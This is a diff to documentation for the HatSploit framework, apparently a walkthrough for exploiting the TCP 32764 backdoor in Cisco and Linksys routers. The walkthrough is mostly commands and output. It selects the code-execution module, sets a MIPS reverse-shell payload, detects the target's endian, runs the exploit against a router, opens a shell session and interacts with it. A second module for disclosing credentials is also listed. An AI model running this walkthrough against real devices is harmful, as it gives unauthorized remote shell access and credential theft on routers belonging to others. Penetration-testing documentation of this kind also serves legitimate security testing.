@@ -6,35 +6,35 @@ Backdoor was found in Cisco devices like Cisco WAP4410N and Linksys WAG200G. Als
 
 HatSploit has few exploits that trigger backdoor and extracts credentials or execute commands leading to payload execution.
 
-* `exploit/linux/multi/32764_code_execution` - Code execution/ Payload execution.
-* `exploit/linux/multi/32764_credentials_disclosure` - Credentials disclosure.
+* `exploit/linux/generic/32764_code_execution` - Code execution/ Payload execution.
+* `exploit/linux/generic/32764_credentials_disclosure` - Credentials disclosure.
 
 ## Practising
 
 First, we need to select this module in HatSploit and configure options.
 
 ```
-(hsf)> use exploit/linux/multi/32764_code_execution
+(hsf)> use exploit/linux/generic/32764_code_execution
 [*] Using default payload linux/mipsbe/shell_reverse_tcp...
 (hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> show options
  
-Module Options (exploit/linux/multi/32764_code_execution):
+Module Options (exploit/linux/generic/32764_code_execution):
  
-    Option     Value                             Required    Description                        
-    ------     -----                             --------    -----------                        
-    BLINDER    no                                yes         Use Blinder instead of payload.    
-    LHOST      0.0.0.0                           yes         Local host to listen on.           
-    LPORT      8888                              yes         Local port to listen on.           
-    PAYLOAD    linux/mipsbe/shell_reverse_tcp    yes         Payload to use.                    
-    RHOST                                        yes         Remote host.                       
+    Option     Value                             Required    Description                 
+    ------     -----                             --------    -----------                 
+    BLINDER    no                                no          Use Blinder.                
+    HOST       192.168.1.1                       yes         Remote host.                
+    LHOST      0.0.0.0                           yes         Local host to listen on.    
+    LPORT      8888                              yes         Local port to listen on.    
+    PAYLOAD    linux/mipsbe/shell_reverse_tcp    yes         Payload to use.             
  
  
 Payload Options (linux/mipsbe/shell_reverse_tcp):
  
-    Option    Value            Required    Description           
-    ------    -----            --------    -----------           
-    CBHOST    192.168.2.110    yes         Connect-back host.    
-    CBPORT    8888             yes         Connect-back port.    
+    Option    Value           Required    Description                
+    ------    -----           --------    -----------                
+    RHOST     192.168.1.95    yes         Remote host to connect.    
+    RPORT     8888            yes         Remote port to connect.
  
 (hsf: exploit: TCP 32764 Backdoor Remote Code Execution)>
 ```
@@ -46,7 +46,7 @@ Also we need to check target's endian, `little` - means `le` at the end of paylo
 HatSploit's module `exploit/linux/multi/32764_code_execution` has command for this purpose - `get_endian`.
 
 ```
-(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> get_endian 192.168.2.1
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> get_endian 192.168.1.1
 [*] Detecting endian...
 [i] Endian detected: big
 (hsf: exploit: TCP 32764 Backdoor Remote Code Execution)>
@@ -55,15 +55,23 @@ HatSploit's module `exploit/linux/multi/32764_code_execution` has command for th
 So, my router has platform with `big` endian, so I should use `linux/mipsbe/shell_reverse_tcp`.
 
 ```
-(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> set rhost 192.168.2.1
-[i] RHOST ==> 192.168.2.1
+(hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> set host 192.168.1.1
+[i] HOST ==> 192.168.1.1
 (hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> run
-[*] Exploiting 192.168.2.1...
-[*] Sending payload stage...      
-[*] Listening on port 8888...
-[*] Executing payload...
-[*] Establishing connection...
-[+] Session 0 opened!
+ 
+[*] Exploiting 192.168.1.1...
+[*] Sending payload stage (272 bytes)...
+[*] Starting TCP listener on port 8888...
+[*] Executing payload stage...     
+[*] Establishing connection (127.0.0.1:49468 -> 0.0.0.0:8888)...
+[+] Shell session 0 opened at 2022-02-21 23:45:33 MSK!
+[*] Interacting with session 0...
+[i] Type quit to stop interaction.
+ 
+pwd
+/
+quit
+[+] Exploit module completed!
 (hsf: exploit: TCP 32764 Backdoor Remote Code Execution)>
 ```
 
@@ -74,9 +82,9 @@ Exploit completed and we got our session.
  
 Opened Sessions:
  
-    ID    Platform    Type     Host           Port
-    --    --------    ----     ----           ----
-    0     linux       shell    192.168.1.2    8888
+    ID    Platform    Architecture    Type     Host           Port    
+    --    --------    ------------    ----     ----           ----    
+    0     linux       mipsbe          shell    192.168.1.1    8888    
  
 (hsf: exploit: TCP 32764 Backdoor Remote Code Execution)> sessions -i 0
 [*] Interacting with session 0...
